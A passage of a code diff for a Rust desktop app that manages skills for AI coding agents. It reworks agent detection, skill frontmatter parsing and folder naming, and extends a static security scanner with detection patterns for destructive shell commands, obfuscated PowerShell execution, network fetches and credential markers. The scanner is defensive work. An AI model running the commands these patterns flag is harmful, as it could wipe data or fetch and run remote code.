@@ -1,3 +1,7 @@
+use jsonc_parser::{
+    ParseOptions,
+    cst::{CstInputValue, CstObject, CstRootNode},
+};
 use notify::{Config, EventKind, RecommendedWatcher, RecursiveMode, Watcher};
 use reqwest::blocking::Client;
 use rusqlite::{Connection, OptionalExtension, params};
@@ -7,7 +11,7 @@ use std::{
     fs,
     io::{Read, Write},
     net::{IpAddr, SocketAddr, ToSocketAddrs},
-    path::{Path, PathBuf},
+    path::{Component, Path, PathBuf},
     sync::{Mutex, OnceLock},
     time::{SystemTime, UNIX_EPOCH},
 };
@@ -16,7 +20,7 @@ use tauri::{
     menu::{Menu, MenuItem},
     tray::TrayIconBuilder,
 };
-use tauri_plugin_global_shortcut::{GlobalShortcutExt, Shortcut, ShortcutState};
+use tauri_plugin_global_shortcut::{GlobalShortcutExt, Modifiers, Shortcut, ShortcutState};
 use zip::ZipArchive;
 
 static STORAGE_WATCHER: OnceLock<Mutex<Option<RecommendedWatcher>>> = OnceLock::new();
@@ -67,7 +71,12 @@ struct Agent {
     name: String,
     custom: bool,
     detected: bool,
-    executable_found: bool,
+    /// What proves the agent is installed, such as the path of its command.
+    detected_by: Option<String>,
+    /// The agent is not installed, but its configuration folder still exists.
+    leftover_config: bool,
+    /// The user's correction: "shown", "hidden", or None for automatic detection.
+    presence: Option<String>,
     config_path: Option<String>,
     skill_path: Option<String>,
     manual_path: Option<String>,
@@ -179,6 +188,8 @@ struct McpServerDetail {
     duplicate: bool,
     compatible_agents: Vec<String>,
     credential_stored: bool,
+    /// Connects to a URL instead of starting a command.
+    remote: bool,
     command: Option<String>,
     args: Vec<String>,
 }
@@ -206,6 +217,14 @@ struct ActiveAgent {
 
 #[derive(Clone, Debug, Serialize, Deserialize)]
 #[serde(rename_all = "camelCase")]
+struct RestoreResult {
+    state: AppState,
+    restored: usize,
+    skipped: usize,
+}
+
+#[derive(Clone, Debug, Serialize, Deserialize)]
+#[serde(rename_all = "camelCase")]
 struct GitHubAuthStatus {
     token_stored: bool,
 }
@@ -222,6 +241,8 @@ struct InstallationRecord {
 const GLOBAL_DIRECTORY_DEFAULT: &str = "agents_use_global_directory";
 
 const DEFAULT_LAUNCHER_ACCELERATOR: &str = "Ctrl+Shift+Space";
+
+const SECURITY_DISCLAIMER: &str = "Static checks can produce false positives and cannot prove a skill safe. Dependency checks use the public OSV service when network access is available; versions and private dependencies may not be fully represented. No skill files or scripts were executed.";
 
 fn app_dir() -> Result<PathBuf, String> {
     #[cfg(windows)]
@@ -319,13 +340,19 @@ fn initialize_storage_layout(storage: &Path) -> Result<(), String> {
     Ok(())
 }
 
-fn storage_usage_bytes(root: &Path) -> Result<u64, String> {
+/// Unreadable entries are skipped: the size is informational and must not stop the app
+/// from loading, for example when the library is a drive root with protected folders.
+fn storage_usage_bytes(root: &Path) -> u64 {
     let mut total = 0u64;
     let mut pending = vec![root.to_path_buf()];
     while let Some(directory) = pending.pop() {
-        for entry in fs::read_dir(directory).map_err(|error| error.to_string())? {
-            let entry = entry.map_err(|error| error.to_string())?;
-            let metadata = fs::symlink_metadata(entry.path()).map_err(|error| error.to_string())?;
+        let Ok(entries) = fs::read_dir(directory) else {
+            continue;
+        };
+        for entry in entries.flatten() {
+            let Ok(metadata) = fs::symlink_metadata(entry.path()) else {
+                continue;
+            };
             if metadata.file_type().is_symlink() {
                 continue;
             }
@@ -336,7 +363,7 @@ fn storage_usage_bytes(root: &Path) -> Result<u64, String> {
             }
         }
     }
-    Ok(total)
+    total
 }
 
 fn db() -> Result<Connection, String> {
@@ -438,6 +465,28 @@ fn handle_shortcut<R: tauri::Runtime>(
     });
 }
 
+/// A global shortcut takes its keys away from every other application, so typing keys
+/// need Ctrl, Alt, or the Windows key. Function keys can be used alone.
+fn validate_accelerator(accelerator: &str) -> Result<(), String> {
+    let shortcut = accelerator
+        .parse::<Shortcut>()
+        .map_err(|error| format!("Invalid keyboard shortcut: {error}"))?;
+    let function_key = shortcut
+        .key
+        .to_string()
+        .strip_prefix('F')
+        .is_some_and(|number| number.parse::<u8>().is_ok());
+    if function_key
+        || shortcut
+            .mods
+            .intersects(Modifiers::CONTROL | Modifiers::ALT | Modifiers::SUPER)
+    {
+        Ok(())
+    } else {
+        Err("Include Ctrl, Alt, or the Windows key in the shortcut, for example Ctrl+Alt+K".into())
+    }
+}
+
 /// Compares parsed shortcuts, because the plugin formats them differently from
 /// user input ("shift+control+Space" for "Ctrl+Shift+Space").
 fn is_same_shortcut(accelerator: &str, triggered: &Shortcut) -> bool {
@@ -486,27 +535,133 @@ fn open_launcher<R: tauri::Runtime>(app: &tauri::AppHandle<R>, triggered: &Short
     }
 }
 
-/// Searches PATH in-process; spawning `where` would flash a console window.
-fn is_executable(name: &str) -> bool {
-    let Some(path) = std::env::var_os("PATH") else {
-        return false;
-    };
-    let extensions = if cfg!(windows) {
-        std::env::var("PATHEXT").unwrap_or_else(|_| ".COM;.EXE;.BAT;.CMD".into())
-    } else {
-        String::new()
-    };
-    std::env::split_paths(&path).any(|directory| {
-        extensions.split(';').any(|extension| {
-            // symlink_metadata also sees Microsoft Store app execution aliases.
-            fs::symlink_metadata(directory.join(format!("{name}{extension}")))
-                .is_ok_and(|metadata| !metadata.is_dir())
-        })
-    })
+/// How to recognize an installed agent. A configuration folder is not proof: it stays
+/// behind after uninstalling, and other tools create it too.
+struct AgentDefinition {
+    id: &'static str,
+    name: &'static str,
+    config: PathBuf,
+    skills: PathBuf,
+    commands: &'static [&'static str],
+    /// Program files, relative to a folder that applications are installed in.
+    apps: &'static [&'static str],
+    /// Editor extension IDs, in lower case.
+    extensions: &'static [&'static str],
+    /// VS Code includes the agent, so it counts once its configuration folder exists.
+    bundled_with_vscode: bool,
 }
 
-fn agent_definitions() -> Vec<(String, String, PathBuf, PathBuf, bool, Option<&'static str>)> {
-    let home = if cfg!(windows) {
+/// The places that are searched for installed agents.
+struct InstallLocations {
+    commands: Vec<PathBuf>,
+    apps: Vec<PathBuf>,
+    extensions: Vec<PathBuf>,
+}
+
+impl InstallLocations {
+    fn system() -> Self {
+        let home = home_directory();
+        let mut commands = std::env::var_os("PATH")
+            .map(|path| std::env::split_paths(&path).collect::<Vec<_>>())
+            .unwrap_or_default();
+        // An app started from the desktop can have an older PATH than a terminal.
+        commands.push(home.join(".local").join("bin"));
+        commands.push(home.join(".bun").join("bin"));
+        commands.push(app_data_directory().join("npm"));
+        let mut apps = Vec::new();
+        if let Some(local) = std::env::var_os("LOCALAPPDATA").map(PathBuf::from) {
+            apps.push(local.join("Programs"));
+            apps.push(local);
+        }
+        apps.extend(std::env::var_os("ProgramFiles").map(PathBuf::from));
+        if cfg!(target_os = "macos") {
+            apps.push(PathBuf::from("/Applications"));
+        }
+        let extensions = [".vscode", ".vscode-insiders", ".cursor", ".windsurf"]
+            .iter()
+            .map(|editor| home.join(editor).join("extensions"))
+            .collect();
+        Self {
+            commands,
+            apps,
+            extensions,
+        }
+    }
+
+    /// Searches in-process; spawning `where` would flash a console window.
+    fn command(&self, name: &str) -> Option<PathBuf> {
+        let extensions = if cfg!(windows) {
+            std::env::var("PATHEXT").unwrap_or_else(|_| ".COM;.EXE;.BAT;.CMD".into())
+        } else {
+            String::new()
+        };
+        self.commands
+            .iter()
+            // VS Code adds a `copilot` placeholder to PATH even if Copilot is never used.
+            .filter(|directory| !directory.ends_with("copilot-shim"))
+            .flat_map(|directory| {
+                extensions
+                    .split(';')
+                    .map(|extension| directory.join(format!("{name}{}", extension.to_lowercase())))
+                    .collect::<Vec<_>>()
+            })
+            // symlink_metadata also sees Microsoft Store app execution aliases.
+            .find(|path| fs::symlink_metadata(path).is_ok_and(|metadata| !metadata.is_dir()))
+    }
+
+    fn app(&self, relative: &str) -> Option<PathBuf> {
+        self.apps
+            .iter()
+            .map(|root| root.join(relative))
+            .find(|path| path.exists())
+    }
+
+    fn extension(&self, id: &str) -> Option<PathBuf> {
+        self.extensions.iter().find_map(|root| {
+            // Editors list removed extensions here until their folders are deleted.
+            let removed = fs::read_to_string(root.join(".obsolete"))
+                .ok()
+                .and_then(|text| serde_json::from_str::<serde_json::Value>(&text).ok())
+                .unwrap_or_default();
+            fs::read_dir(root).ok()?.flatten().find_map(|entry| {
+                let folder = entry.file_name().to_string_lossy().to_string();
+                let version = folder
+                    .to_lowercase()
+                    .strip_prefix(id)?
+                    .strip_prefix('-')?
+                    .to_string();
+                let installed = version.starts_with(|first: char| first.is_ascii_digit())
+                    && removed.get(&folder).is_none()
+                    && entry.path().join("package.json").is_file();
+                installed.then(|| entry.path())
+            })
+        })
+    }
+
+    fn has_vscode(&self) -> bool {
+        self.command("code").is_some()
+            || self.app("Microsoft VS Code/Code.exe").is_some()
+            || self.app("Visual Studio Code.app").is_some()
+    }
+
+    /// Describes what proves that the agent is installed.
+    fn find(&self, agent: &AgentDefinition) -> Option<String> {
+        if let Some(path) = agent.commands.iter().find_map(|name| self.command(name)) {
+            return Some(format!("Command: {}", path.display()));
+        }
+        if let Some(path) = agent.apps.iter().find_map(|app| self.app(app)) {
+            return Some(format!("Application: {}", path.display()));
+        }
+        if let Some(path) = agent.extensions.iter().find_map(|id| self.extension(id)) {
+            return Some(format!("Editor extension: {}", path.display()));
+        }
+        (agent.bundled_with_vscode && agent.config.is_dir() && self.has_vscode())
+            .then(|| format!("Built into VS Code, used in {}", agent.config.display()))
+    }
+}
+
+fn home_directory() -> PathBuf {
+    if cfg!(windows) {
         std::env::var("USERPROFILE")
             .map(PathBuf::from)
             .unwrap_or_else(|_| PathBuf::from("C:\\"))
@@ -514,8 +669,12 @@ fn agent_definitions() -> Vec<(String, String, PathBuf, PathBuf, bool, Option<&'
         std::env::var("HOME")
             .map(PathBuf::from)
             .unwrap_or_else(|_| PathBuf::from("/tmp"))
-    };
-    let appdata = if cfg!(windows) {
+    }
+}
+
+fn app_data_directory() -> PathBuf {
+    let home = home_directory();
+    if cfg!(windows) {
         std::env::var("APPDATA")
             .map(PathBuf::from)
             .unwrap_or_else(|_| home.join("AppData").join("Roaming"))
@@ -525,80 +684,70 @@ fn agent_definitions() -> Vec<(String, String, PathBuf, PathBuf, bool, Option<&'
         std::env::var("XDG_CONFIG_HOME")
             .map(PathBuf::from)
             .unwrap_or_else(|_| home.join(".config"))
+    }
+}
+
+fn agent_definitions() -> Vec<AgentDefinition> {
+    let home = home_directory();
+    let agent = |id, name, folder: &str| AgentDefinition {
+        id,
+        name,
+        config: home.join(folder),
+        skills: home.join(folder).join("skills"),
+        commands: &[],
+        apps: &[],
+        extensions: &[],
+        bundled_with_vscode: false,
     };
     vec![
-        (
-            "codex".into(),
-            "OpenAI Codex".into(),
-            home.join(".codex"),
-            home.join(".codex").join("skills"),
-            true,
-            Some("codex"),
-        ),
-        (
-            "claude".into(),
-            "Claude Code".into(),
-            home.join(".claude"),
-            home.join(".claude").join("skills"),
-            true,
-            Some("claude"),
-        ),
-        (
-            "cursor".into(),
-            "Cursor".into(),
-            home.join(".cursor"),
-            home.join(".cursor").join("skills"),
-            true,
-            Some("cursor"),
-        ),
-        (
-            "windsurf".into(),
-            "Windsurf".into(),
-            home.join(".codeium").join("windsurf"),
-            home.join(".codeium").join("windsurf").join("skills"),
-            true,
-            Some("windsurf"),
-        ),
-        (
-            "gemini".into(),
-            "Gemini CLI".into(),
-            home.join(".gemini"),
-            home.join(".gemini").join("skills"),
-            true,
-            Some("gemini"),
-        ),
-        (
-            "copilot".into(),
-            "GitHub Copilot".into(),
-            home.join(".copilot"),
-            home.join(".copilot").join("skills"),
-            true,
-            Some("copilot"),
-        ),
-        (
-            "cline".into(),
-            "Cline".into(),
-            appdata.join("Code").join("User"),
-            home.join(".cline").join("skills"),
-            true,
-            None,
-        ),
-        (
-            "continue".into(),
-            "Continue".into(),
-            home.join(".continue"),
-            home.join(".continue").join("skills"),
-            true,
-            None,
-        ),
-        (
-            "goose".into(),
-            "Goose".into(),
-            appdata.join("Block").join("goose"),
-            home.join(".config").join("goose").join("skills"),
-            true,
-            Some("goose"),
-        ),
+        AgentDefinition {
+            commands: &["codex"],
+            extensions: &["openai.chatgpt"],
+            ..agent("codex", "OpenAI Codex", ".codex")
+        },
+        AgentDefinition {
+            commands: &["claude"],
+            extensions: &["anthropic.claude-code"],
+            ..agent("claude", "Claude Code", ".claude")
+        },
+        AgentDefinition {
+            commands: &["cursor", "cursor-agent"],
+            apps: &["cursor/Cursor.exe", "Cursor.app"],
+            ..agent("cursor", "Cursor", ".cursor")
+        },
+        AgentDefinition {
+            commands: &["windsurf"],
+            apps: &["Windsurf/Windsurf.exe", "Windsurf.app"],
+            config: home.join(".codeium").join("windsurf"),
+            skills: home.join(".codeium").join("windsurf").join("skills"),
+            ..agent("windsurf", "Windsurf", ".codeium")
+        },
+        AgentDefinition {
+            commands: &["gemini"],
+            ..agent("gemini", "Gemini CLI", ".gemini")
+        },
+        AgentDefinition {
+            commands: &["copilot"],
+            extensions: &["github.copilot", "github.copilot-chat"],
+            bundled_with_vscode: true,
+            ..agent("copilot", "GitHub Copilot", ".copilot")
+        },
+        AgentDefinition {
+            commands: &["cline"],
+            extensions: &["saoudrizwan.claude-dev"],
+            ..agent("cline", "Cline", ".cline")
+        },
+        AgentDefinition {
+            commands: &["cn"],
+            extensions: &["continue.continue"],
+            ..agent("continue", "Continue", ".continue")
+        },
+        AgentDefinition {
+            commands: &["goose"],
+            config: app_data_directory().join("Block").join("goose"),
+            skills: home.join(".config").join("goose").join("skills"),
+            ..agent("goose", "Goose", ".config")
+        },
     ]
 }
 
@@ -608,86 +757,53 @@ fn read_skill_metadata(dir: &Path) -> Option<Skill> {
         return None;
     }
     let folder_name = dir.file_name()?.to_string_lossy().to_string();
-    let text = fs::read_to_string(&skill_file).unwrap_or_default();
-    let mut name = folder_name.clone();
+    let bytes = fs::read(&skill_file).unwrap_or_default();
+    let text = String::from_utf8_lossy(&bytes);
+    let (frontmatter, body) = split_frontmatter(&text);
+    let mut name = folder_name;
     let mut description = String::new();
     let mut category = "General".to_string();
     let mut version = None;
     let mut author = None;
     let mut compatibility = Vec::new();
     let mut dependencies = Vec::new();
-    let mut list_field: Option<&str> = None;
 
-    if text.starts_with("---") {
-        if let Some(end) = text[3..].find("---") {
-            let frontmatter = &text[3..3 + end];
-            for line in frontmatter.lines() {
-                let trimmed = line.trim();
-                if let Some(field) = list_field {
-                    if let Some(item) = trimmed.strip_prefix("- ") {
-                        let item = item.trim().trim_matches('"').trim_matches('\'');
-                        if !item.is_empty() {
-                            match field {
-                                "compatibility" => compatibility.push(item.to_string()),
-                                "dependencies" => dependencies.push(item.to_string()),
-                                _ => {}
-                            }
-                        }
-                        continue;
-                    }
-                }
-                let (key, value) = line
-                    .split_once(':')
-                    .map(|(k, v)| (k.trim(), v.trim()))
-                    .unwrap_or(("", ""));
-                list_field = None;
-                match key {
-                    "name" => {
-                        if !value.is_empty() {
-                            name = value.trim_matches('"').to_string();
-                        }
-                    }
-                    "description" if !value.starts_with(['>', '|']) => {
-                        description = value.trim_matches('"').to_string()
-                    }
-                    "description" => description = block_text(frontmatter),
-                    "category" => category = value.trim_matches('"').to_string(),
-                    "version" => version = Some(value.trim_matches('"').to_string()),
-                    "author" => {
-                        if !value.is_empty() {
-                            author = Some(value.trim_matches('"').to_string());
-                        }
-                    }
-                    "compatibility" | "agents" => {
-                        if value.is_empty() {
-                            list_field = Some("compatibility");
-                        } else {
-                            compatibility.extend(parse_metadata_list(value));
-                        }
-                    }
-                    "dependencies" => {
-                        if value.is_empty() {
-                            list_field = Some("dependencies");
-                        } else {
-                            dependencies.extend(parse_metadata_list(value));
-                        }
-                    }
-                    _ => {}
+    for field in frontmatter_fields(&frontmatter) {
+        match field.key {
+            "name" => {
+                if let Some(value) = field.text() {
+                    name = value;
                 }
             }
+            "description" => description = field.text().unwrap_or_default(),
+            "category" => category = field.text().unwrap_or(category),
+            "version" => version = field.text(),
+            "author" => author = field.text(),
+            "compatibility" | "agents" => compatibility.extend(field.list()),
+            "dependencies" => dependencies.extend(field.list()),
+            // The skill format allows extra details in a nested `metadata` map.
+            "metadata" => {
+                for nested in frontmatter_fields(&dedent(&field.continuation)) {
+                    match nested.key {
+                        "category" => category = nested.text().unwrap_or(category),
+                        "version" => version = version.or(nested.text()),
+                        "author" => author = author.or(nested.text()),
+                        "compatibility" | "agents" => compatibility.extend(nested.list()),
+                        "dependencies" => dependencies.extend(nested.list()),
+                        _ => {}
+                    }
+                }
+            }
+            _ => {}
         }
     }
 
     if description.is_empty() {
-        description = text
+        description = body
             .lines()
-            .find(|line| {
-                !line.trim().is_empty()
-                    && !line.trim_start().starts_with('#')
-                    && !line.trim_start().starts_with('-')
-            })
+            .map(str::trim)
+            .find(|line| !line.is_empty() && !line.starts_with(['#', '-']))
             .unwrap_or("No description provided")
-            .trim()
             .to_string();
     }
 
@@ -706,16 +822,141 @@ fn read_skill_metadata(dir: &Path) -> Option<Skill> {
     })
 }
 
-fn block_text(frontmatter: &str) -> String {
-    frontmatter
-        .lines()
-        .skip_while(|line| !line.starts_with("description:"))
-        .skip(1)
-        .take_while(|line| line.starts_with([' ', '\t']) || line.trim().is_empty())
-        .map(str::trim)
-        .filter(|line| !line.is_empty())
-        .collect::<Vec<_>>()
-        .join(" ")
+/// Splits a SKILL.md file into its frontmatter lines and the text after them.
+fn split_frontmatter(text: &str) -> (Vec<&str>, &str) {
+    let text = text.trim_start_matches('\u{feff}');
+    let mut lines = text.split_inclusive('\n');
+    let Some(first) = lines.next().filter(|line| line.trim_end() == "---") else {
+        return (Vec::new(), text);
+    };
+    let mut offset = first.len();
+    let mut frontmatter = Vec::new();
+    for line in lines {
+        offset += line.len();
+        if line.trim_end() == "---" {
+            return (frontmatter, &text[offset..]);
+        }
+        frontmatter.push(line.trim_end());
+    }
+    (Vec::new(), text)
+}
+
+struct FrontmatterField<'a> {
+    key: &'a str,
+    value: &'a str,
+    /// Lines that belong to this key: indented lines, and list items at any indentation.
+    continuation: Vec<&'a str>,
+}
+
+impl FrontmatterField<'_> {
+    fn text(&self) -> Option<String> {
+        let continued = self
+            .continuation
+            .iter()
+            .map(|line| line.trim())
+            .filter(|line| !line.is_empty());
+        let text = if self.value.starts_with(['>', '|']) {
+            continued.collect::<Vec<_>>().join(" ")
+        } else {
+            let joined = std::iter::once(self.value)
+                .chain(continued)
+                .collect::<Vec<_>>()
+                .join(" ");
+            yaml_scalar(&joined)
+        };
+        (!text.is_empty()).then_some(text)
+    }
+
+    fn list(&self) -> Vec<String> {
+        let items = self
+            .continuation
+            .iter()
+            .filter_map(|line| line.trim().strip_prefix("- "))
+            .map(yaml_scalar)
+            .filter(|item| !item.is_empty())
+            .collect::<Vec<_>>();
+        if items.is_empty() {
+            self.text()
+                .map(|text| parse_metadata_list(&text))
+                .unwrap_or_default()
+        } else {
+            items
+        }
+    }
+}
+
+/// Reads the unindented `key: value` pairs, so text inside a value is never taken for a key.
+fn frontmatter_fields<'a>(lines: &[&'a str]) -> Vec<FrontmatterField<'a>> {
+    let mut fields: Vec<FrontmatterField<'a>> = Vec::new();
+    for &line in lines {
+        if line.is_empty() || line.starts_with([' ', '\t']) || line.starts_with("- ") {
+            if let Some(field) = fields.last_mut() {
+                field.continuation.push(line);
+            }
+        } else if let Some((key, value)) = line.split_once(':') {
+            if !line.starts_with('#') {
+                fields.push(FrontmatterField {
+                    key: key.trim(),
+                    value: value.trim(),
+                    continuation: Vec::new(),
+                });
+            }
+        }
+    }
+    fields
+}
+
+fn dedent<'a>(lines: &[&'a str]) -> Vec<&'a str> {
+    let indent = |line: &str| line.len() - line.trim_start_matches([' ', '\t']).len();
+    let common = lines
+        .iter()
+        .filter(|line| !line.trim().is_empty())
+        .map(|line| indent(line))
+        .min()
+        .unwrap_or(0);
+    lines
+        .iter()
+        .map(|line| line.get(common..).unwrap_or_default())
+        .collect()
+}
+
+/// Removes matching quotes, or a trailing comment from an unquoted value.
+fn yaml_scalar(value: &str) -> String {
+    let value = value.trim();
+    for quote in ['"', '\''] {
+        let Some(rest) = value.strip_prefix(quote) else {
+            continue;
+        };
+        let mut text = String::new();
+        let mut characters = rest.char_indices().peekable();
+        while let Some((index, character)) = characters.next() {
+            let next = characters.peek().map(|(_, next)| *next);
+            if quote == '"' && character == '\\' && matches!(next, Some('"' | '\\')) {
+                text.extend(characters.next().map(|(_, escaped)| escaped));
+            } else if quote == '\'' && character == quote && next == Some(quote) {
+                text.push(quote);
+                characters.next();
+            } else if character == quote {
+                let after = rest[index + 1..].trim_start();
+                if after.is_empty() || after.starts_with('#') {
+                    return text;
+                }
+                break;
+            } else {
+                text.push(character);
+            }
+        }
+        return value.to_string();
+    }
+    if value.starts_with('#') {
+        return String::new();
+    }
+    value
+        .split(" #")
+        .next()
+        .unwrap_or_default()
+        .trim()
+        .to_string()
 }
 
 fn exact_version(spec: &str) -> Option<&str> {
@@ -797,6 +1038,18 @@ fn directory_hash(root: &Path) -> Result<String, String> {
         }
     }
     Ok(format!("{hash:x}"))
+}
+
+/// Removes the `\\?\` prefix that Windows canonicalization adds. Agents cannot open such a
+/// path once it is written with forward slashes.
+fn plain_path(path: &str) -> String {
+    if let Some(share) = path.strip_prefix(r"\\?\UNC\") {
+        return format!(r"\\{share}");
+    }
+    path.strip_prefix(r"\\?\")
+        .filter(|rest| rest.as_bytes().get(1) == Some(&b':'))
+        .unwrap_or(path)
+        .to_string()
 }
 
 fn create_directory_link(source: &Path, target: &Path) -> Result<(), String> {
@@ -938,6 +1191,28 @@ fn resolve_agent_directory(
     }
 }
 
+const PRESENCE_PREFIX: &str = "agent_presence:";
+
+/// The user's corrections to agent detection, by agent ID.
+fn agent_presence(conn: &Connection) -> Result<HashMap<String, String>, String> {
+    let mut statement = conn
+        .prepare("SELECT substr(key, length(?1) + 1), value FROM settings WHERE substr(key, 1, length(?1))=?1")
+        .map_err(|error| error.to_string())?;
+    let rows = statement
+        .query_map([PRESENCE_PREFIX], |row| Ok((row.get(0)?, row.get(1)?)))
+        .map_err(|error| error.to_string())?;
+    rows.collect::<Result<_, _>>()
+        .map_err(|error| error.to_string())
+}
+
+fn is_present(presence: Option<&str>, found: bool) -> bool {
+    match presence {
+        Some("shown") => true,
+        Some("hidden") => false,
+        _ => found,
+    }
+}
+
 fn detect_agents() -> Result<Vec<Agent>, String> {
     let conn = db()?;
     let library = storage_path()?.map(|storage| skills_root(&storage));
@@ -963,9 +1238,12 @@ fn detect_agents() -> Result<Vec<Agent>, String> {
         manual.insert(row.0, row.1);
     }
 
+    let presence = agent_presence(&conn)?;
+    let locations = InstallLocations::system();
     let mut result = Vec::new();
-    for (id, name, config, default_skill, supports, executable) in agent_definitions() {
-        let native_path = default_skill.to_string_lossy().to_string();
+    for definition in agent_definitions() {
+        let id = definition.id.to_string();
+        let native_path = definition.skills.to_string_lossy().to_string();
         let directory = resolve_agent_directory(
             manual.get(&id).map(String::as_str),
             global_by_default,
@@ -973,29 +1251,24 @@ fn detect_agents() -> Result<Vec<Agent>, String> {
             &native_path,
         );
         let skill_count = scan_directory(Path::new(&directory.path)).len();
-        let config_exists = config.exists();
-        // The global directory always exists, so it says nothing about this agent.
-        let skill_exists = if directory.global {
-            default_skill.exists()
-        } else {
-            Path::new(&directory.path).exists()
-        };
-        let executable_found = executable
-            .map(is_executable)
-            .unwrap_or_else(|| config_exists);
+        let detected_by = locations.find(&definition);
+        let presence = presence.get(&id).cloned();
+        let detected = is_present(presence.as_deref(), detected_by.is_some());
         result.push(Agent {
             id,
-            name,
+            name: definition.name.into(),
             custom: false,
-            detected: executable_found || config_exists || skill_exists,
-            executable_found,
-            config_path: Some(config.to_string_lossy().to_string()),
+            detected,
+            leftover_config: detected_by.is_none() && definition.config.is_dir(),
+            detected_by,
+            presence,
+            config_path: Some(definition.config.to_string_lossy().to_string()),
             skill_path: Some(directory.path),
             manual_path: directory.manual,
             native_path: Some(native_path),
             uses_global_directory: directory.global,
             skill_count,
-            supports_native_skills: supports,
+            supports_native_skills: true,
         });
     }
     let mut statement = conn
@@ -1013,6 +1286,7 @@ fn detect_agents() -> Result<Vec<Agent>, String> {
         .collect::<Result<Vec<_>, _>>()
         .map_err(|error| error.to_string())?;
     for (id, name, registered_path) in custom_rows {
+        let registered_path = plain_path(&registered_path);
         let directory = resolve_agent_directory(
             manual.get(&id).map(String::as_str),
             false,
@@ -1026,7 +1300,9 @@ fn detect_agents() -> Result<Vec<Agent>, String> {
             name,
             custom: true,
             detected,
-            executable_found: false,
+            detected_by: None,
+            leftover_config: false,
+            presence: None,
             config_path: None,
             manual_path: (!directory.global).then(|| directory.path.clone()),
             skill_path: Some(directory.path),
@@ -1177,12 +1453,13 @@ fn save_zip_file(
     if destination
         .extension()
         .and_then(|extension| extension.to_str())
-        != Some("zip")
+        .is_none_or(|extension| !extension.eq_ignore_ascii_case("zip"))
     {
         return Err("Choose a destination ending in .zip".into());
     }
-    if destination.exists() {
-        return Err("The selected ZIP file already exists; choose a different name".into());
+    // The save dialog already asked before replacing a file.
+    if destination.is_dir() {
+        return Err("A folder with that name already exists; choose a different name".into());
     }
     let parent = destination
         .parent()
@@ -1286,17 +1563,51 @@ fn safe_destination_name(skill_name: &str) -> String {
     let mut result = skill_name
         .chars()
         .map(|c| {
-            if c.is_ascii_alphanumeric() || c == '-' || c == '_' || c == '.' {
-                c
+            let invisible = matches!(c, '\u{200e}' | '\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2066}'..='\u{2069}');
+            let allowed = if c.is_ascii() {
+                c.is_ascii_alphanumeric() || c == '-' || c == '_' || c == '.'
             } else {
-                '-'
-            }
+                !c.is_whitespace() && !c.is_control() && !invisible
+            };
+            if allowed { c } else { '-' }
         })
         .collect::<String>();
     while result.contains("--") {
         result = result.replace("--", "-");
     }
-    result.trim_matches('-').to_string().to_lowercase()
+    let mut result = result.trim_matches(['-', '.']).to_lowercase();
+    // Device names are invalid folder names on Windows, and a "skills" folder would be
+    // mistaken for the library root.
+    let stem = result.split('.').next().unwrap_or_default();
+    let numbered_device = ["com", "lpt"].iter().any(|device| {
+        stem.strip_prefix(device)
+            .is_some_and(|number| number.len() == 1 && number.as_bytes()[0].is_ascii_digit())
+    });
+    if numbered_device || ["con", "prn", "aux", "nul"].contains(&stem) || result == "skills" {
+        result = format!("skill-{result}");
+    }
+    result
+}
+
+/// Picks the folder for a new skill. A folder that is not a skill, such as the built-in
+/// "Research" category, does not block a skill with the same name.
+fn new_skill_destination(library: &Path, skill_name: &str) -> Result<PathBuf, String> {
+    let name = safe_destination_name(skill_name);
+    if name.is_empty() {
+        return Err("Skill name cannot be used as a storage folder name".into());
+    }
+    for candidate in [name.clone(), format!("{name}-skill")] {
+        let destination = library.join(candidate);
+        if !destination.exists() {
+            return Ok(destination);
+        }
+        if destination.join("SKILL.md").is_file() {
+            break;
+        }
+    }
+    Err(format!(
+        "A skill named '{skill_name}' already exists in central storage"
+    ))
 }
 
 fn builtin_sources() -> Vec<SkillSource> {
@@ -1511,6 +1822,50 @@ fn check_dependency_vulnerabilities(path: &Path) -> Vec<SecurityFinding> {
     }
 }
 
+/// True for `rm` with both the recursive and force options, in any order or spelling.
+/// Expects lowercase text.
+fn has_recursive_force_rm(line: &str) -> bool {
+    let words = line.split_whitespace().collect::<Vec<_>>();
+    words.iter().enumerate().any(|(index, word)| {
+        let command = word.trim_start_matches(|c: char| !c.is_ascii_alphanumeric() && c != '/');
+        if command != "rm" && !command.ends_with("/rm") {
+            return false;
+        }
+        let options = words[index + 1..]
+            .iter()
+            .take_while(|word| word.starts_with('-'))
+            .collect::<Vec<_>>();
+        let has = |short: char, long: &str| {
+            options.iter().any(|option| {
+                **option == long || (!option.starts_with("--") && option.contains(short))
+            })
+        };
+        has('r', "--recursive") && has('f', "--force")
+    })
+}
+
+/// Expects lowercase text.
+fn has_dangerous_command(text: &str) -> bool {
+    [
+        "format-volume",
+        "mkfs.",
+        "invoke-expression",
+        "powershell -enc",
+        "-encodedcommand",
+        "|iex",
+        "| iex",
+        "iex(",
+        "iex (",
+        "iex $",
+    ]
+    .iter()
+    .any(|pattern| text.contains(pattern))
+        || text.lines().any(|line| {
+            has_recursive_force_rm(line)
+                || (line.contains("remove-item") && line.contains("-recurse"))
+        })
+}
+
 fn inspect_skill_path(path: &Path) -> Result<SecurityReport, String> {
     let skill =
         read_skill_metadata(path).ok_or_else(|| "Could not read skill metadata".to_string())?;
@@ -1632,7 +1987,8 @@ fn inspect_skill_path(path: &Path) -> Result<SecurityReport, String> {
                 );
             }
             if [
-                "-----begin private key-----",
+                // Also matches RSA, EC, OpenSSH, and encrypted keys.
+                "private key-----",
                 "github_pat_",
                 "ghp_",
                 "aws_secret_access_key",
@@ -1649,17 +2005,7 @@ fn inspect_skill_path(path: &Path) -> Result<SecurityReport, String> {
                     "Text contains a pattern commonly associated with a credential. Values are not shown.",
                 );
             }
-            if [
-                "rm -rf",
-                "remove-item -recurse",
-                "format-volume",
-                "mkfs.",
-                "invoke-expression",
-                "powershell -enc",
-            ]
-            .iter()
-            .any(|pattern| text.contains(pattern))
-            {
+            if has_dangerous_command(&text) {
                 add(
                     "Shell commands",
                     "high",
@@ -1669,6 +2015,8 @@ fn inspect_skill_path(path: &Path) -> Result<SecurityReport, String> {
             if text.contains("curl ")
                 || text.contains("wget ")
                 || text.contains("invoke-webrequest")
+                || text.contains("iwr ")
+                || text.contains("http://")
                 || text.contains("https://")
             {
                 add(
@@ -1694,11 +2042,12 @@ fn inspect_skill_path(path: &Path) -> Result<SecurityReport, String> {
         skill_name: skill.name,
         risk_level: risk_level.into(),
         findings,
